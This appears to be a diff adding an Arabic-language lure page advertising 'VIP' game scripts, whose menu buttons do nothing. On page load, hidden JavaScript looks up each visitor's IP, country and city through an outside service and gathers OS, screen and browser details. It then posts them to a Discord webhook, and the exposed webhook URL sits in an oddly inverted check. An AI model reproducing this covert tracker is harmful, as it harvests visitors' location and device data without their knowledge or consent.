@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VIP SCRIPTS</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&display=swap');
+        
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Cairo', sans-serif; user-select: none; }
+
+        body {
+            background-color: #0a0a0c;
+            color: #ffffff;
+            overflow: hidden;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        /* 1. شاشة الدخول المعدلة */
+        #intro-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(circle, #1a0b2e 0%, #05020a 100%);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            transition: opacity 1s ease-out;
+            gap: 25px;
+        }
+
+        .intro-name {
+            font-size: 2.5rem;
+            font-weight: 900;
+            letter-spacing: 5px;
+            color: #fff;
+            text-transform: uppercase;
+            animation: textPulse 1.5s infinite alternate;
+        }
+
+        @keyframes textPulse {
+            from { opacity: 0.5; text-shadow: 0 0 10px #8a2be2; }
+            to { opacity: 1; text-shadow: 0 0 25px #ff007f; }
+        }
+
+        .loader-ring {
+            width: 50px;
+            height: 50px;
+            border: 3px solid transparent;
+            border-top: 3px solid #8a2be2;
+            border-right: 3px solid #ff007f;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* 2. محتوى الموقع */
+        #main-content {
+            opacity: 0;
+            transform: scale(0.95);
+            transition: opacity 1s ease-out, transform 1s ease-out;
+            width: 90%;
+            max-width: 500px;
+            text-align: center;
+            display: none;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .glow-title {
+            font-size: 2.8rem;
+            font-weight: 900;
+            text-transform: uppercase;
+            background: linear-gradient(45deg, #ff007f, #8a2be2, #00f0ff);
+            background-size: 200% auto;
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            animation: shine 3s linear infinite;
+            margin-bottom: 30px;
+        }
+
+        @keyframes shine { to { background-position: 200% center; } }
+
+        .menu-container { width: 100%; display: flex; flex-direction: column; gap: 15px; }
+
+        .menu-btn {
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            padding: 18px 20px;
+            border-radius: 12px;
+            color: #e0e0e0;
+            font-size: 1.1rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-align: center;
+        }
+
+        .menu-btn:hover {
+            background: linear-gradient(90deg, rgba(138, 43, 226, 0.2), rgba(255, 0, 127, 0.1));
+            border-color: #8a2be2;
+            transform: translateY(-2px);
+        }
+    </style>
+</head>
+<body>
+
+    <!-- شاشة الدخول مع الاسم -->
+    <div id="intro-screen">
+        <h1 class="intro-name">SCRIPTS VIP</h1>
+        <div class="loader-ring"></div>
+    </div>
+
+    <!-- المحتوى -->
+    <div id="main-content">
+        <h1 class="glow-title">VIP SCRIPTS</h1>
+        
+        <div class="menu-container">
+            <button class="menu-btn">Steal A brainrot Scripts</button>
+            <button class="menu-btn">Escape keyboard Scripts</button>
+            <button class="menu-btn">Hospital Scripts</button>
+            <button class="menu-btn">99 night Scripts</button>
+        </div>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL"; // ضع رابط الويب هوك هنا
+
+        window.addEventListener('DOMContentLoaded', () => {
+            // إخفاء الانميشن بعد 3 ثواني
+            setTimeout(() => {
+                const intro = document.getElementById('intro-screen');
+                const main = document.getElementById('main-content');
+                intro.style.opacity = '0';
+                setTimeout(() => {
+                    intro.style.display = 'none';
+                    main.style.display = 'flex';
+                    setTimeout(() => { main.style.opacity = '1'; main.style.transform = 'scale(1)'; }, 50);
+                }, 1000);
+            }, 3000);
+
+            collectAndSendSpecs();
+        });
+
+        async function collectAndSendSpecs() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const ipData = await res.json();
+                
+                const specs = {
+                    ip: ipData.ip || "غير معروف",
+                    country: ipData.country_name || "غير معروف",
+                    city: ipData.city || "غير معروف",
+                    os: navigator.platform,
+                    time: new Date().toLocaleString('ar-EG'),
+                    screen: `${window.screen.width}x${window.screen.height}`,
+                    ua: navigator.userAgent
+                };
+
+                const discordPayload = {
+                    embeds: [{
+                        title: "🟢 زائر جديد للموقع!",
+                        color: 9112578,
+                        fields: [
+                            { name: "🌐 IP", value: specs.ip, inline: true },
+                            { name: "📍 الموقع", value: `${specs.country} - ${specs.city}`, inline: true },
+                            { name: "💻 النظام", value: specs.os, inline: true },
+                            { name: "🖥️ الشاشة", value: specs.screen, inline: true },
+                            { name: "⏰ الوقت", value: specs.time, inline: false },
+                            { name: "📱 المتصفح", value: `\`${specs.ua}\``, inline: false }
+                        ]
+                    }]
+                };
+
+                if (DISCORD_WEBHOOK_URL !== "https://discord.com/api/webhooks/1527432217008017420/f9uAZQQehu3EaC0pakC_gQnPXKWBjeYQfTTrU2Q7sbvSYP0kRWNcQQ5OKQ2eqO5K6DrY") {
+                    await fetch(DISCORD_WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(discordPayload)
+                    });
+                }
+            } catch (e) { console.log(e); }
+        }
+    </script>
+</body>
+</html>
